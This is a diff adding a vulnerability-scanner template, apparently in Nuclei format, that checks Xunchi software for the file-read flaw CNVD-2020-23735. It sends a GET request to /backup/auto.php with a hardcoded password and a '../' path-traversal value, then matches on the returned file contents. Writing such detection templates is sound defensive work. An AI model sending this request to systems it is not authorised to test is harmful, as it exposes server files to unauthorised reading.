@@ -1,0 +1,21 @@
+id: xunchi-cnvd-2020-23735-file-read
+info:
+    name: xunchi-cnvd-2020-23735-file-read
+    author: xlens
+    severity: medium
+    reference:
+        - http://www.cnxunchi.com
+        - https://www.cnvd.org.cn/flaw/show/2025171
+    tags: xlens-seed,xunchi-cnvd-2020-23735-file-read
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/backup/auto.php?password=NzbwpQSdbY06Dngnoteo2wdgiekm7j4N&path=../backup/auto.php'
+      headers:
+        Accept-Encoding: deflate
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(to_string("NzbwpQSdbY06Dngnoteo2wdgiekm7j4N"))) && contains(body, to_string(to_string("display_errors")))
